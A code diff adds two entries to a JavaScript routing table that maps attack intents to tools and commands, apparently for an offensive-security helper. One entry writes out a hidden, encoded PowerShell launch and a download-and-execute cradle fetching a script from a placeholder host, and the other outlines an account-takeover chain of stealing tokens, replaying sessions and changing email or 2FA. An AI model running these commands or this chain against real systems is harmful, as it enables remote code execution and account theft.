@@ -312,6 +312,20 @@ const ROUTES = [
     payloads: ["cors"],
   },
   {
+    intent: "powershell-encoded",
+    keys: ["powershell encoded", "encodedcommand", "powershell -enc", "powershell dropper"],
+    tools: ["powershell", "pwsh", "base64"],
+    cmd: "powershell -nop -w hidden -enc <base64 UTF-16LE> ; tạo payload: [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($script)) ; IEX (New-Object Net.WebClient).DownloadString('http://host/p.ps1')",
+    payloads: ["powershell"],
+  },
+  {
+    intent: "account-takeover",
+    keys: ["account takeover", "account-takeover", "chiếm tài khoản", "session hijack"],
+    tools: ["Burp", "curl", "probe/web-probe.mjs"],
+    cmd: "chuỗi ATO: leak token/cookie (XSS/IDOR) → replay session → đổi email/2FA → giữ quyền; kiểm cookie SameSite/HttpOnly, token reset tái sử dụng, OAuth redirect_uri",
+    payloads: ["account-takeover"],
+  },
+  {
     intent: "xslt-injection",
     keys: ["xslt injection", "xslt-injection", "xpath injection", "xpath"],
     tools: ["Burp", "curl", "xmllint", "xsltproc"],
